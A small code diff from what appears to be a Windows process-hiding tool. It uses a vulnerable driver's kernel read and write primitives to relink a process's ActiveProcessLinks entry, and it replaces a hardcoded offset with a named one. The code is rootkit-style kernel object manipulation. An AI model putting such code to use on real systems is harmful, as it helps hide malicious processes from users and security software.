@@ -113,7 +113,7 @@ void unhidebyaddr(VulnerableDriver& driver, UINT64 addr, const kerneloffsets& of
     UINT64 sysflink;
     driver.Read(&sysflink, systemeprocess + offsets.EP_ActiveProcessLinks, 0x8);
     //patching your own program by changing the blink -> the flink of system
-    driver.Write(addr + offsets.EP_ActiveProcessLinks + 0x8, systemeprocess + 0x1d8);
+    driver.Write(addr + offsets.EP_ActiveProcessLinks + 0x8, systemeprocess + offsets.EP_ActiveProcessLinks); //was 1d8
     //now patch your flink -> the old flink
     driver.Write(addr + offsets.EP_ActiveProcessLinks, sysflink);
     //patch the old flink's blink to your own flink. 
